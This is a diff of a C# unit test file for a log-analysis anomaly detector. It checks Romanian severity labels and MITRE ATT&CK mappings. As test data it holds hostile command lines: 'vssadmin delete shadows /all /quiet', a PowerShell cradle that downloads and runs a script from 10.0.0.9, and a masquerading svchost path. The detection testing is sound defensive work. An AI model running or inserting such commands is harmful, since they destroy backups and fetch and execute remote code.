@@ -170,6 +170,9 @@ namespace LogAnalyzer.UI.Tests
             var a = Of(Started(S32 + "vssadmin.exe", "vssadmin delete shadows /all /quiet", S32 + "cmd.exe"));
             Assert.Equal("Critică", a.SeverityRo);
             Assert.Contains("T1490", a.MitreTtpRo);
+            // the page and the risk factors name the tactic in Romanian
+            Assert.Equal("T1098 (Persistență)", Of(GroupChanged(4732, "-", "S-1-5-21-1-2-3-1105", "Administrators", "S-1-5-32-544")).MitreTtpRo);
+            Assert.Equal("Evitarea apărării", new AnomalyDetectionEngine().DetectAnomalies([Started(@"C:\Users\Public\svchost.exe", "svchost.exe")]).Single(i => i.MitreTechniqueId == "T1036.005").MitreTacticName);
             Assert.Contains("vssadmin delete shadows /all /quiet", a.ThreatScenarioRo);
             Assert.Equal("Ridicată", Of(Script("IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.9/a.ps1')")).SeverityRo);
             var masked = Of(Started(@"C:\Users\Public\svchost.exe", @"C:\Users\Public\svchost.exe -k netsvcs"));
